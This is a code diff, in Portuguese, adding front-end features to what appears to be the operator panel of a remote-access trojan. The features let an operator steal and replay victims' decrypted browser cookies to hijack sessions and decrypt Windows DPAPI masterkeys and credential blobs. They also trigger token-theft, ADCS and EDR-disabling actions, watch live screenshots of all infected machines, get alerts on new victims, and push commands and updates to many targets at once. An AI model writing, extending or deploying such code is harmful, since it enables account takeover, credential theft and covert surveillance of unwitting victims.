+  const close = document.createElement('button');
+  close.textContent = 'x';
+  close.style.cssText = 'float:right;border:0;background:transparent;color:#94a3b8;font-size:20px;cursor:pointer;line-height:1';
+  close.onclick = () => overlay.remove();
+  box.append(close, title, note, form);
+  overlay.appendChild(box);
+  overlay.onclick = (e) => { if (e.target === overlay) overlay.remove(); };
+  document.body.appendChild(overlay);
+}
+
+function replayCookieMatches(cookie, targetHost) {
+  const host = String(cookie.host || '').replace(/^\./, '').toLowerCase();
+  const target = String(targetHost || '').toLowerCase();
+  return Boolean(host) && (target === host || target.endsWith('.' + host));
+}
+
+function replayNormalize(result) {
+  let value = result;
+  for (let i = 0; i < 3 && typeof value === 'string'; i++) {
+    try { value = JSON.parse(value); } catch { break; }
+  }
+  return value;
+}
+
+async function openReplay() {
+  if (!state.selected) { toast('selecione uma maquina primeiro', 'err'); return; }
+  if (!window.panelReplay || typeof window.panelReplay.open !== 'function') {
+    toast('Session Replay abre janela autenticada apenas no 2PLAYERS-Painel.exe', 'err');
+    return;
+  }
+  const overlay = document.createElement('div');
+  overlay.style.cssText = 'position:fixed;inset:0;background:rgba(0,0,0,.68);z-index:100000;display:flex;align-items:center;justify-content:center;padding:16px';
+  const box = document.createElement('div');
+  box.style.cssText = 'background:#0f172a;border:1px solid #334155;border-radius:14px;width:min(620px,94vw);padding:18px;color:#e2e8f0;font:13px system-ui;box-shadow:0 24px 70px rgba(0,0,0,.6)';
+  const title = document.createElement('h3');
+  title.textContent = 'SESSION REPLAY';
+  title.style.cssText = 'margin:0 0 8px;font-size:16px';
+  const note = document.createElement('p');
+  note.textContent = 'Captura os cookies decifrados pelo ABE v20 do alvo selecionado e abre o site numa janela isolada do painel .exe. Use somente em ambiente autorizado.';
+  note.style.cssText = 'margin:0 0 12px;color:#94a3b8;line-height:1.45';
+  const urlLabel = document.createElement('label');
+  urlLabel.textContent = 'URL autenticada (ex.: https://site.com/)';
+  urlLabel.style.cssText = 'color:#94a3b8;font-size:12px';
+  const urlInput = document.createElement('input');
+  urlInput.type = 'url';
+  urlInput.placeholder = 'https://...';
+  urlInput.style.cssText = 'width:100%;padding:9px;background:#070d18;border:1px solid #334155;border-radius:8px;color:#e2e8f0;margin:4px 0 10px';
+  const status = document.createElement('div');
+  status.style.cssText = 'min-height:20px;color:#94a3b8;font-size:12px;margin-bottom:6px';
+  const actions = document.createElement('div');
+  actions.style.cssText = 'display:flex;gap:8px;justify-content:flex-end';
+  const cancel = document.createElement('button');
+  cancel.textContent = 'fechar';
+  cancel.className = 'iconbtn';
+  cancel.onclick = () => overlay.remove();
+  const capture = document.createElement('button');
+  capture.textContent = 'capturar sessao';
+  capture.className = 'iconbtn';
+  const open = document.createElement('button');
+  open.textContent = 'abrir replay';
+  open.className = 'iconbtn primary';
+  let cookies = [];
+  async function doCapture() {
+    capture.disabled = true;
+    open.disabled = true;
+    try {
+      status.textContent = 'executando ABE v20 no alvo...';
+      const result = replayNormalize(await run('abe_v20', {}, { quiet: true, timeout: 180000 }));
+      if (!result || !result.ok) throw new Error(result && result.error ? result.error : 'ABE v20 falhou');
+      cookies = [];
+      for (const perfil of (result.perfis || [])) {
+        for (const cookie of (perfil.cookies || [])) cookies.push(cookie);
+      }
+      status.textContent = cookies.length + ' cookies capturados de ' + ((result.perfis || []).length) + ' perfil(is).';
+    } catch (error) {
+      cookies = [];
+      status.textContent = 'erro: ' + (error && error.message ? error.message : String(error));
+    } finally {
+      capture.disabled = false;
+      open.disabled = false;
+    }
+  }
+  capture.onclick = doCapture;
+  open.onclick = async () => {
+    const raw = urlInput.value.trim();
+    if (!/^https?:\/\//i.test(raw)) { status.textContent = 'informe uma URL http/https'; return; }
+    let target;
+    try { target = new URL(raw); } catch { status.textContent = 'URL invalida'; return; }
+    if (!cookies.length) await doCapture();
+    if (!cookies.length) return;
+    const matched = cookies.filter((cookie) => replayCookieMatches(cookie, target.hostname));
+    status.textContent = 'abrindo ' + target.hostname + ' com ' + matched.length + ' cookie(s)...';
+    open.disabled = true;
+    try {
+      const response = await window.panelReplay.open({ url: target.toString(), cookies: matched });
+      if (!response || !response.ok) throw new Error(response && response.error ? response.error : 'replay falhou');
+      status.textContent = 'replay aberto em janela isolada.';
+    } catch (error) {
+      status.textContent = 'erro: ' + (error && error.message ? error.message : String(error));
+    } finally {
+      open.disabled = false;
+    }
+  };
+  actions.append(cancel, capture, open);
+  box.append(title, note, urlLabel, urlInput, status, actions);
+  const close = document.createElement('button');
+  close.textContent = 'x';
+  close.style.cssText = 'float:right;border:0;background:transparent;color:#94a3b8;font-size:20px;cursor:pointer;line-height:1';
+  close.onclick = () => overlay.remove();
+  box.prepend(close);
+  overlay.appendChild(box);
+  overlay.onclick = (event) => { if (event.target === overlay) overlay.remove(); };
+  document.body.appendChild(overlay);
+}
+
+async function fileToBase64(file) {
+  const bytes = new Uint8Array(await file.arrayBuffer());
+  let binary = '';
+  const chunk = 0x8000;
+  for (let i = 0; i < bytes.length; i += chunk) {
+    binary += String.fromCharCode.apply(null, bytes.subarray(i, i + chunk));
+  }
+  return btoa(binary);
+}
+
+function openDpapiOffline() {
+  const overlay = document.createElement('div');
+  overlay.style.cssText = 'position:fixed;inset:0;background:rgba(0,0,0,.68);z-index:100000;display:flex;align-items:center;justify-content:center;padding:16px';
+  const box = document.createElement('div');
+  box.style.cssText = 'background:#0f172a;border:1px solid #334155;border-radius:14px;width:min(680px,94vw);max-height:92vh;overflow:auto;padding:18px;color:#e2e8f0;font:13px system-ui;box-shadow:0 24px 70px rgba(0,0,0,.6)';
+  const title = document.createElement('h3');
+  title.textContent = 'DPAPI OFFLINE';
+  title.style.cssText = 'margin:0 0 8px;font-size:16px';
+  const note = document.createElement('p');
+  note.textContent = 'Decripta masterkey e blob DPAPI no servidor, sem executar nada no alvo. O masterkey/blob sao do bundle coletado; a senha e o SID do usuario sao necessarios.';
+  note.style.cssText = 'margin:0 0 12px;color:#94a3b8;line-height:1.45';
+  const makeLabel = (text) => {
+    const label = document.createElement('div');
+    label.textContent = text;
+    label.style.cssText = 'color:#94a3b8;font-size:12px;margin-top:8px';
+    return label;
+  };
+  const inputStyle = 'width:100%;padding:8px;background:#070d18;border:1px solid #334155;border-radius:8px;color:#e2e8f0;margin-top:3px';
+  const mkLabel = makeLabel('Masterkey (Microsoft\\Protect\\<SID>\\<guid>)');
+  const mkInput = document.createElement('input');
+  mkInput.type = 'file';
+  mkInput.style.cssText = inputStyle;
+  const passLabel = makeLabel('Senha do usuario');
+  const passInput = document.createElement('input');
+  passInput.type = 'password';
+  passInput.autocomplete = 'off';
+  passInput.style.cssText = inputStyle;
+  const sidLabel = makeLabel('SID (ex.: S-1-5-21-...-1000)');
+  const sidInput = document.createElement('input');
+  sidInput.type = 'text';
+  sidInput.placeholder = 'S-1-5-...';
+  sidInput.style.cssText = inputStyle;
+  const blobLabel = makeLabel('Blob DPAPI (opcional; Credential/Vault/ProtectedData)');
+  const blobInput = document.createElement('input');
+  blobInput.type = 'file';
+  blobInput.style.cssText = inputStyle;
+  const entropyLabel = makeLabel('Entropy em hex (opcional)');
+  const entropyInput = document.createElement('input');
+  entropyInput.type = 'text';
+  entropyInput.placeholder = 'opcional';
+  entropyInput.style.cssText = inputStyle;
+  const status = document.createElement('div');
+  status.style.cssText = 'min-height:20px;color:#94a3b8;font-size:12px;margin:10px 0 6px';
+  const result = document.createElement('pre');
+  result.style.cssText = 'display:none;white-space:pre-wrap;word-break:break-all;background:#070d18;border:1px solid #334155;border-radius:8px;padding:10px;color:#cbd5e1;font:12px ui-monospace,Consolas,monospace;max-height:200px;overflow:auto';
+  const actions = document.createElement('div');
+  actions.style.cssText = 'display:flex;gap:8px;justify-content:flex-end;margin-top:8px';
+  const close = document.createElement('button');
+  close.textContent = 'fechar';
+  close.className = 'iconbtn';
+  close.onclick = () => overlay.remove();
+  const runBtn = document.createElement('button');
+  runBtn.textContent = 'decriptar';
+  runBtn.className = 'iconbtn primary';
+  runBtn.onclick = async () => {
+    if (!mkInput.files || !mkInput.files[0]) {
+      status.textContent = 'selecione o arquivo masterkey';
+      return;
+    }
+    if (!passInput.value) {
+      status.textContent = 'informe a senha';
+      return;
+    }
+    const sid = sidInput.value.trim();
+    if (!/^S-1-5(-[0-9]+)+$/.test(sid)) {
+      status.textContent = 'SID invalido';
+      return;
+    }
+    runBtn.disabled = true;
+    status.textContent = 'executando dpapi_offline...';
+    result.style.display = 'none';
+    try {
+      const payload = {
+        masterkey_b64: await fileToBase64(mkInput.files[0]),
+        password: passInput.value,
+        sid,
+      };
+      if (blobInput.files && blobInput.files[0]) payload.blob_b64 = await fileToBase64(blobInput.files[0]);
+      if (entropyInput.value.trim()) payload.entropy_hex = entropyInput.value.trim();
+      const response = await api('/api/dpapi/offline', 'POST', payload);
+      if (!response || !response.ok) throw new Error(response && response.error ? response.error : 'falha');
+      let text = 'MASTERKEY: ' + response.masterkey_hex;
+      if (response.plaintext) text += '\n\nPLAINTEXT (' + response.encoding + '):\n' + response.plaintext;
+      result.textContent = text;
+      result.style.display = 'block';
+      status.textContent = 'concluido.';
+    } catch (error) {
+      status.textContent = 'erro: ' + (error && error.message ? error.message : String(error));
+    } finally {
+      runBtn.disabled = false;
+    }
+  };
+  actions.append(close, runBtn);
+  box.append(title, note, mkLabel, mkInput, passLabel, passInput, sidLabel, sidInput, blobLabel, blobInput, entropyLabel, entropyInput, status, result, actions);
+  overlay.appendChild(box);
+  overlay.onclick = (event) => { if (event.target === overlay) overlay.remove(); };
+  document.body.appendChild(overlay);
+}
+
+const arsenalReady = () => {
+  const bind = (id, fn) => { const el = $(id); if (el) el.onclick = fn; };
+  bind('prtInitBtn', prtInit);
+  bind('prtExchangeBtn', prtExchange);
+  bind('asmBtn', runAssembly);
+  bind('adcsBtn', runAdcs);
+  bind('edrBtn', runEdrFreeze);
+  refreshArsenalTarget();
+};
+arsenalReady();
+
+let moveGate = 0;
+function fire(type, payload = {}) {
+  if (!state.selected) return;
+  queueCommand(state.selected, type, payload).catch(() => {});
+}
+
+/* ------------------------------------------------ saude da frota */
+// Responde a pergunta que o operador faz de manha: quem caiu, quem esta com
+// build velho e quem nunca falou direito.
+function classificarAlvo(c, versaoAtual) {
+  const visto = Number(c.last_seen_ms || 0);
+  const minutos = visto ? (Date.now() - visto) / 60000 : 999999;
+  if (minutos < 2) return { estado: 'ok', peso: 0, label: 'online' };
+  if (c.ver && versaoAtual && c.ver !== versaoAtual) return { estado: 'velho', peso: 1, label: 'build antiga' };
+  if (minutos < 60) return { estado: 'ok', peso: 0, label: 'visto ha ' + Math.round(minutos) + ' min' };
+  if (minutos < 1440) return { estado: 'atencao', peso: 2, label: 'visto ha ' + Math.round(minutos / 60) + ' h' };
+  return { estado: 'caido', peso: 3, label: 'caido ha ' + Math.round(minutos / 1440) + ' d' };
+}
+
+function refreshFrota() {
+  const wrap = $('frotaWrap');
+  if (!wrap) return;
+  if (!state.clients.length) {
+    wrap.innerHTML = '<div class="empty">nenhum alvo ainda</div>';
+    return;
+  }
+  const versoes = new Map();
+  for (const c of state.clients) if (c.ver) versoes.set(c.ver, (versoes.get(c.ver) || 0) + 1);
+  let atual = '';
+  let maior = 0;
+  for (const [v, n] of versoes) if (n > maior) { maior = n; atual = v; }
+  const linhas = state.clients
+    .map((c) => ({ c, info: classificarAlvo(c, atual) }))
+    .sort((a, b) => b.info.peso - a.info.peso || String(a.c.name || '').localeCompare(String(b.c.name || '')));
+  const cor = { ok: 'var(--ok)', atencao: 'var(--warn)', velho: 'var(--warn)', caido: 'var(--bad)' };
+  wrap.innerHTML = '<table><thead><tr><th>alvo</th><th>estado</th><th>build</th><th>pais</th><th>sistema</th><th>capac.</th><th></th></tr></thead><tbody>' +
+    linhas.map(({ c, info }) => '<tr data-id="' + esc(c.id) + '">' +
+      '<td><b>' + esc(c.name || c.id) + '</b><div class="dim" style="font-size:11px">' + esc(c.user || '') + '</div></td>' +
+      '<td style="color:' + cor[info.estado] + '">' + esc(info.label) + '</td>' +
+      '<td class="mono dim">' + esc(c.ver || '-') + '</td>' +
+      '<td>' + (c.flag ? c.flag + ' ' : '') + esc(c.country || '') + '</td>' +
+      '<td class="dim">' + esc((c.os || '').replace('Windows ', 'Win ')) + '</td>' +
+      '<td>' + cap_badge(c) + '</td>' +
+      '<td><button class="iconbtn" data-frota-id="' + esc(c.id) + '">abrir</button></td></tr>').join('') +
+    '</tbody></table>';
+  wrap.querySelectorAll('[data-frota-id]').forEach((botao) => {
+    botao.onclick = () => {
+      state.selected = botao.dataset.frotaId;
+      machines_sig = '';
+      const aba = document.querySelector('.nav button[data-tab="machines"]');
+      if (aba) aba.click();
+      renderMachines();
+    };
+  });
+}
+
+/* ------------------------------------------------ modo TV */
+// Tela cheia com a miniatura de cada alvo, atualizando sozinha. Feita para
+// deixar num monitor: cada celula mostra o nome, o estado e a ultima tela.
+let tvTimer = null;
+let tvVistos = null;          // ids ja plotados: alvo novo faz a bolha pulsar
+let tvMapaSig = '';           // assinatura do ultimo mapa: evita redesenho a toa
+
+// Mapa grande do Modo TV: mesma projecao do dashboard em 720x280, com onda de
+// pulso no pais de cada alvo que apareceu desde o ultimo desenho.
+function tvDesenharMapa() {
+  const svg = $('tvMapa');
+  if (!svg) return;
+  const porPais = new Map();
+  const novos = new Set();
+  const vistos = tvVistos || new Set();
+  for (const c of state.clients) {
+    const xy = pais_xy(c.country, c.country_label);
+    if (!xy) continue;
+    const chave = xy.join(',');
+    const info = porPais.get(chave) || { n: 0, lat: xy[0], lon: xy[1], rotulo: c.country_label || c.country || '', pulso: false };
+    info.n++;
+    if (!vistos.has(c.id)) { info.pulso = true; novos.add(c.id); }
+    porPais.set(chave, info);
+  }
+  tvVistos = vistos;
+  for (const id of novos) tvVistos.add(id);
+  // Nao redesenha o SVG a cada 3 s se nada mudou: evita o piscar do mapa.
+  const assinatura = [...porPais.values()].map((p) => (p.rotulo || '') + ':' + p.n).sort().join('|');
+  if (assinatura === tvMapaSig && !novos.size) return;
+  tvMapaSig = assinatura;
+  let html = '<rect x="0" y="0" width="720" height="280" fill="#0b1220"/>';
+  for (let lon = -150; lon <= 150; lon += 30) {
+    const x = ((lon + 180) / 360) * 720;
+    html += '<line x1="' + x.toFixed(1) + '" y1="0" x2="' + x.toFixed(1) + '" y2="280" stroke="#16233a" stroke-width="1"/>';
+  }
+  for (let lat = -60; lat <= 60; lat += 30) {
+    const y = ((90 - lat) / 180) * 280;
+    html += '<line x1="0" y1="' + y.toFixed(1) + '" x2="720" y2="' + y.toFixed(1) + '" stroke="#16233a" stroke-width="1"/>';
+  }
+  for (const p of porPais.values()) {
+    const x = ((p.lon + 180) / 360) * 720;
+    const y = ((90 - p.lat) / 180) * 280;
+    const r = Math.min(22, 4 + Math.sqrt(p.n) * 3.4);
+    if (p.pulso) {
+      html += '<circle cx="' + x.toFixed(1) + '" cy="' + y.toFixed(1) + '" r="' + (r * 0.5).toFixed(1) +
+        '" fill="none" stroke="#4ade80" stroke-width="2" class="tv-pulso"/>';
+    }
+    html += '<circle cx="' + x.toFixed(1) + '" cy="' + y.toFixed(1) + '" r="' + (r * 1.9).toFixed(1) +
+      '" fill="rgba(74,222,128,.14)"/>';
+    html += '<circle cx="' + x.toFixed(1) + '" cy="' + y.toFixed(1) + '" r="' + r.toFixed(1) + '" fill="#4ade80">' +
+      '<title>' + esc(p.rotulo) + ' Â· ' + p.n + ' alvo(s) Â· ' + continente(p.lat, p.lon) + '</title></circle>';
+    if (p.n > 1) {
+      html += '<text x="' + (x + r + 4).toFixed(1) + '" y="' + (y + 4).toFixed(1) +
+        '" fill="#e2e8f0" font-size="11" font-family="Consolas,monospace">' + p.n + '</text>';
+    }
+  }
+  svg.innerHTML = html;
+}
+
+function tvDesenhar() {
+  const grade = $('tvGrid');
+  if (!grade) return;
+  tvDesenharMapa();
+  const lista = state.clients.slice().sort((a, b) => Number(b.online) - Number(a.online));
+  $('tvContagem').textContent = lista.filter((c) => c.online).length + ' online de ' + lista.length;
+  if (!lista.length) { grade.innerHTML = '<div class="empty">nenhum alvo</div>'; return; }
+  grade.innerHTML = lista.map((c) => '<div style="border:1px solid var(--line);border-radius:12px;overflow:hidden;background:var(--glass)">' +
+    '<img data-tv-id="' + esc(c.id) + '" style="width:100%;display:block;aspect-ratio:16/10;object-fit:cover;background:#000" src="' + q('/api/client/screen?client=' + encodeURIComponent(c.id) + '&tv=' + Date.now()) + '">' +
+    '<div style="padding:6px 8px;display:flex;align-items:center;gap:6px">' +
+    '<span class="dot ' + (c.online ? 'on' : '') + '"></span>' +
+    '<b style="font-size:12px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap">' + esc(c.name || c.id) + '</b>' +
+    '<span class="dim" style="margin-left:auto;font-size:11px">' + esc(c.country || '') + '</span>' +
+    '</div></div>').join('');
+}
+
+function tvAtualizar() {
+  tvDesenharMapa();
+  // Se o Modo TV abriu antes do primeiro /api/clients, o grid ficou vazio:
+  // assim que a lista chega, redesenha as miniaturas.
+  const grade = $('tvGrid');
+  if (grade && !grade.querySelector('[data-tv-id]') && state.clients.length) {
+    tvDesenhar();
+    return;
+  }
+  document.querySelectorAll('[data-tv-id]').forEach((img) => {
+    img.src = q('/api/client/screen?client=' + encodeURIComponent(img.dataset.tvId) + '&tv=' + Date.now());
+  });
+}
+
+function tvAbrir() {
+  $('tvModo').style.display = 'block';
+  tvDesenhar();
+  if (tvTimer) clearInterval(tvTimer);
+  tvTimer = setInterval(() => {
+    if ($('tvModo').style.display === 'none') return;
+    tvAtualizar();
+  }, 3000);
+}
+
+function tvFechar() {
+  $('tvModo').style.display = 'none';
+  tvVistos = null;
+  tvMapaSig = '';
+  try { localStorage.removeItem(TV_CHAVE); } catch (erro) { /* sem storage */ }
+  if (tvTimer) { clearInterval(tvTimer); tvTimer = null; }
+}
+
+/* ------------------------------------------------ alertas */
+// Quedas de alvo e vencimentos chegam em /api/alerts; o pill so aparece quando
+// existe algo nas ultimas 24 h. Clicar mostra a lista.
+async function refreshAlertas() {
+  try {
+    const dados = await api('/api/alerts');
+    const lista = (dados && dados.alerts) || [];
+    const pill = $('pillAlertas');
+    if (!pill) return;
+    if (!lista.length) { pill.style.display = 'none'; return; }
+    pill.style.display = '';
+    pill.querySelector('b').textContent = String(lista.length);
+    pill.style.color = lista.some((a) => a.kind === 'alerta_queda') ? 'var(--bad)' : 'var(--warn)';
+    pill.onclick = () => {
+      const texto = lista.map((a) => new Date(a.at).toLocaleString('pt-BR') + '  ' + a.kind + '  ' + (a.detail || '')).join('\n');
+      alert(texto);
+    };
+  } catch { /* sem alertas */ }
+}
+
+/* ------------------------------------------------ notificacao do navegador */
+// O toast so aparece com a aba aberta. A Notification API avisa mesmo em segundo
+// plano - util para "entrou alvo novo" enquanto o operador faz outra coisa.
+let notificacao_ok = false;
+
+function pedirNotificacao() {
+  try {
+    if (!('Notification' in window)) return;
+    if (Notification.permission === 'granted') { notificacao_ok = true; return; }
+    if (Notification.permission === 'denied') return;
+    Notification.requestPermission().then((estado) => { notificacao_ok = estado === 'granted'; });
+  } catch { /* navegador sem suporte */ }
+}
+
+function avisar(titulo, corpo) {
+  try {
+    if (!notificacao_ok) return;
+    if (document.visibilityState === 'visible') return; // com a aba aberta o toast basta
+    new Notification(titulo, { body: corpo, silent: false });
+  } catch { /* sem permissao */ }
+}
+
+/* ------------------------------------------------ navegacao */
+const titles = { machines: 'Maquinas', opens: 'Aberturas', events: 'Timeline', mitre: 'MITRE ATT&CK', frota: 'Saude da frota', arsenal: 'Arsenal', owner: 'Dono' };
+document.querySelectorAll('.nav button').forEach((button) => {
+  button.onclick = () => {
+    document.querySelectorAll('.nav button').forEach((o) => o.classList.toggle('on', o === button));
+    state.tab = button.dataset.tab;
+    for (const name of ['machines', 'opens', 'events', 'mitre', 'frota', 'arsenal', 'owner']) $('tab-' + name).classList.toggle('hidden', name !== state.tab);
+    $('pageTitle').textContent = titles[state.tab];
+    if (state.tab === 'opens') refreshOpens();
+    if (state.tab === 'events') refreshEvents();
+    if (state.tab === 'mitre') refreshMitre();
+    if (state.tab === 'frota') refreshFrota();
+    if (state.tab === 'arsenal') refreshArsenalTarget();
+  };
+});
+const botaoFrota = $('frotaAtualizar');
+if (botaoFrota) botaoFrota.onclick = () => refreshFrota();
+const botaoMitre = $('mitreAtualizar');
+if (botaoMitre) botaoMitre.onclick = () => refreshMitre();
+$('btnTv').onclick = () => tvAbrir();
+$('tvFechar').onclick = () => tvFechar();
+document.addEventListener('keydown', (evento) => {
+  if (evento.key === 'Escape' && $('tvModo').style.display !== 'none') tvFechar();
+});
+document.querySelectorAll('.dashcard').forEach((card) => {
+  card.onclick = () => {
+    const alvo = card.dataset.filtro || '';
+    state.status = state.status === alvo ? '' : alvo;
+    machines_sig = '';
+    renderMachines();
+  };
+});
+$('search').oninput = (event) => { state.filter = event.target.value.toLowerCase(); renderMachines(); };
+
+// Card de paises: abre a lista, filtra a tabela e deixa um chip para limpar.
+const cardPaisesEl = $('cardPaises');
+if (cardPaisesEl) {
+  cardPaisesEl.onclick = (evento) => {
+    evento.stopPropagation();
+    const menu = $('paisMenu');
+    if (menu && menu.classList.contains('on')) fecharPaises(); else abrirPaises();
+  };
+}
+const filtroPaisOffEl = $('filtroPaisOff');
+if (filtroPaisOffEl) {
+  filtroPaisOffEl.onclick = () => { state.pais = ''; machines_sig = ''; renderMachines(); };
+}
+document.addEventListener('click', (evento) => {
+  const menu = $('paisMenu');
+  if (!menu || !menu.classList.contains('on')) return;
+  if (menu.contains(evento.target)) return;
+  if (cardPaisesEl && cardPaisesEl.contains(evento.target)) return;
+  fecharPaises();
+});
+
+// ------------------------------------------------ selecao multipla
+function renderMulti() {
+  const barra = $('multiBar');
+  if (!barra) return;
+  const total = state.multi.length;
+  barra.style.display = total ? 'flex' : 'none';
+  const contador = $('multiCount');
+  if (contador) contador.textContent = String(total);
+}
+$('machineTableWrap').addEventListener('change', (evento) => {
+  const alvo = evento.target;
+  if (!alvo || !alvo.classList) return;
+  // O "selecionar todos" vive no thead da mesma tabela: a delegacao cobre os
+  // dois casos, inclusive depois de cada redesenho.
+  if (alvo.id === 'chkTodos') {
+    state.multi = alvo.checked ? state.clients.map((c) => c.id) : [];
+    machines_sig = '';
+    renderMachines();
+    renderMulti();
+    return;
+  }
+  if (!alvo.classList.contains('chkAlvo')) return;
+  const id = alvo.dataset.id;
+  const posicao = state.multi.indexOf(id);
+  if (alvo.checked) {
+    if (posicao < 0) state.multi.push(id);
+  } else if (posicao >= 0) {
+    state.multi.splice(posicao, 1);
+  }
+  renderMulti();
+});
+document.querySelectorAll('[data-multi]').forEach((botao) => {
+  botao.onclick = async () => {
+    const tipo = botao.dataset.multi;
+    if (!tipo) {
+      state.multi = [];
+      machines_sig = '';
+      renderMachines();
+      renderMulti();
+      return;
+    }
+    if (!state.multi.length) { toast('selecione ao menos um alvo', 'err'); return; }
+    const alvos = state.multi.slice();
+    if (CONFIRM_REQUIRED.has(tipo) && !confirm('Enviar ' + tipo + ' para ' + alvos.length + ' alvo(s)? Essa acao e de alto impacto.')) return;
+    toast('enviando ' + tipo + ' para ' + alvos.length + ' alvo(s)...');
+    let ok = 0;
+    let falhou = 0;
+    for (const id of alvos) {
+      try {
+        let payload = {};
+        if (tipo === 'update') {
+          const info = await api('/api/client/update-url?client=' + encodeURIComponent(id));
+          if (!info || !info.ok || !info.url) { falhou++; continue; }
+          payload = { url: info.url };
+        }
+        await queueCommand(id, tipo, payload);
+        ok++;
+      } catch (erro) { falhou++; }
+    }
+    toast(tipo + ': ' + ok + ' enviado(s), ' + falhou + ' falha(s)', falhou ? 'err' : 'ok');
+  };
+});
+
+
+/* ------------------------------------------------ lista */
+async function refreshClients() {
+  try {
+    const data = await api('/api/clients');
+    const anteriores = new Set(state.clients.map((c) => c.id));
+    const primeiraCarga = state.clients.length === 0;
+    state.clients = data.clients || [];
+    const online = data.online ?? state.clients.filter((c) => c.online).length;
+    $('pillOnline').innerHTML = '<b>' + online + '</b> online';
+    // Alvo novo: avisa na tela e (se autorizado) no titulo. So depois da
+    // primeira carga, para nao notificar a lista inteira ao abrir o painel.
+    if (!primeiraCarga) {
+      for (const c of state.clients) {
+        if (anteriores.has(c.id)) continue;
+        toast('novo alvo: ' + (c.name || c.id) + ' Â· ' + (c.country || '') + ' Â· ' + (c.os || ''), 'ok');
+        avisar('novo alvo: ' + (c.name || c.id), (c.country || '') + ' ' + (c.os || ''));
+      }
+    }
+    renderMachines();
+    refreshAlertas();
+    refreshAtividade();
+    if (state.selected && !client()) { state.selected = ''; }
+    $('lastRefresh').textContent = new Date().toLocaleTimeString('pt-BR');
+  } catch (error) {
+    $('lastRefresh').textContent = 'falha: ' + error.message;
+  }
+}
+
+let machines_sig = '';
+
+// Painel de numeros: total, online, offline, paises e alvos com build diferente
+// da mais comum (o "desatualizado" e o que precisa receber o exe novo).
+function renderDash() {
+  const lista = state.clients;
+  const online = lista.filter((c) => c.online).length;
+  const paises = new Set(lista.map((c) => c.country || '').filter(Boolean)).size;
+  const contagem = new Map();
+  for (const c of lista) {
+    const v = c.ver || '';
+    if (v) contagem.set(v, (contagem.get(v) || 0) + 1);
+  }
+  let atual = '';
+  let maior = 0;
+  for (const [v, n] of contagem) if (n > maior) { maior = n; atual = v; }
+  const velhos = atual ? lista.filter((c) => c.ver && c.ver !== atual).length : 0;
+  const set = (id, valor) => { const el = $(id); if (el) el.textContent = String(valor); };
+  set('dashTotal', lista.length);
+  set('dashOnline', online);
+  set('dashOffline', lista.length - online);
+  set('dashPaises', paises);
+  set('dashVelho', velhos);
+  document.querySelectorAll('.dashcard').forEach((card) => {
+    const alvo = card.dataset.filtro || '';
+    card.style.background = alvo && alvo === state.status ? 'rgba(255,255,255,.07)' : '';
+  });
+  pintarMapa(lista);
+  pintarPaises(lista);
+}
+
+// ------------------------------------------------ paises
+// O card "paises" abre uma lista com a contagem por pais; escolher um pais
+// filtra a tabela inteira e o filtro fica visivel ao lado do titulo.
+// O card "mapa de alvos" projeta cada pais num equiretangular 360x140. Sem
+// dependencia externa: tabela de lat/lon e aliases de nome para casar com o
+// campo country (ISO) ou country_label (nome) que o geoip devolve.
+const MAPA_LATLON = {
+  BR: [-10, -55], US: [39, -98], CA: [56, -106], MX: [23, -102], AR: [-34, -64],
+  CL: [-33, -71], CO: [4, -72], PE: [-10, -76], VE: [8, -66], EC: [-2, -78],
+  BO: [-17, -65], PY: [-23, -58], UY: [-33, -56], GT: [15, -90], CR: [10, -84],
+  PA: [9, -80], DO: [19, -70], CU: [22, -80], HT: [19, -72], HN: [15, -87],
+  SV: [13, -88], NI: [13, -85], RU: [60, 100], UA: [49, 32], PL: [52, 19],
+  RO: [46, 25], DE: [51, 10], FR: [46, 2], GB: [54, -2], IE: [53, -8],
+  PT: [39, -8], ES: [40, -4], IT: [42, 12], NL: [52, 5], BE: [50, 4],
+  CH: [47, 8], AT: [47, 14], SE: [62, 15], NO: [61, 8], FI: [64, 26],
+  DK: [56, 10], CZ: [50, 15], HU: [47, 19], GR: [39, 22], BG: [43, 25],
+  RS: [44, 21], TR: [39, 35], KZ: [48, 68], CN: [35, 105], JP: [36, 138],
+  KR: [37, 128], IN: [22, 79], PK: [30, 70], BD: [24, 90], ID: [-2, 118],
+  PH: [13, 122], VN: [16, 106], TH: [15, 101], MY: [4, 102], SG: [1, 104],
+  TW: [24, 121], SA: [24, 45], AE: [24, 54], IL: [31, 35], IR: [32, 53],
+  IQ: [33, 44], EG: [27, 30], MA: [32, -6], NG: [9, 8], ZA: [-29, 24],
+  KE: [0, 38], ET: [9, 40], AU: [-25, 134], NZ: [-41, 174],
+};
+const MAPA_NOMES = {
+  brazil: 'BR', brasil: 'BR', 'united states': 'US', 'estados unidos': 'US',
+  usa: 'US', canada: 'CA', mexico: 'MX', argentina: 'AR', chile: 'CL',
+  colombia: 'CO', peru: 'PE', venezuela: 'VE', ecuador: 'EC', bolivia: 'BO',
+  paraguay: 'PY', uruguay: 'UY', portugal: 'PT', spain: 'ES', espanha: 'ES',
+  france: 'FR', franca: 'FR', germany: 'DE', alemanha: 'DE', italy: 'IT',
+  italia: 'IT', 'united kingdom': 'GB', 'reino unido': 'GB', ireland: 'IE',
+  netherlands: 'NL', belgium: 'BE', switzerland: 'CH', austria: 'AT',
+  sweden: 'SE', norway: 'NO', finland: 'FI', denmark: 'DK', poland: 'PL',
+  ukraine: 'UA', romania: 'RO', russia: 'RU', 'russia federacao': 'RU',
+  turkey: 'TR', turquia: 'TR', greece: 'GR', bulgaria: 'BG', serbia: 'RS',
+  czechia: 'CZ', 'czech republic': 'CZ', hungary: 'HU', china: 'CN',
+  japan: 'JP', japao: 'JP', 'south korea': 'KR', 'coreia do sul': 'KR',
+  india: 'IN', pakistan: 'PK', bangladesh: 'BD', indonesia: 'ID',
+  philippines: 'PH', vietnam: 'VN', thailand: 'TH', malaysia: 'MY',
+  singapore: 'SG', taiwan: 'TW', 'saudi arabia': 'SA', 'arabia saudita': 'SA',
+  'united arab emirates': 'AE', israel: 'IL', iran: 'IR', iraq: 'IQ',
+  egypt: 'EG', egito: 'EG', morocco: 'MA', marrocos: 'MA', nigeria: 'NG',
+  'south africa': 'ZA', 'africa do sul': 'ZA', kenya: 'KE', ethiopia: 'ET',
+  australia: 'AU', 'new zealand': 'NZ', 'nova zelandia': 'NZ',
+};
+function pais_xy(country, rotulo) {
+  const iso = String(country || '').toUpperCase();
+  if (MAPA_LATLON[iso]) return MAPA_LATLON[iso];
+  const nome = String(rotulo || '').toLowerCase().trim();
+  const achado = MAPA_NOMES[nome] || MAPA_NOMES[String(country || '').toLowerCase().trim()];
+  return achado ? MAPA_LATLON[achado] : null;
+}
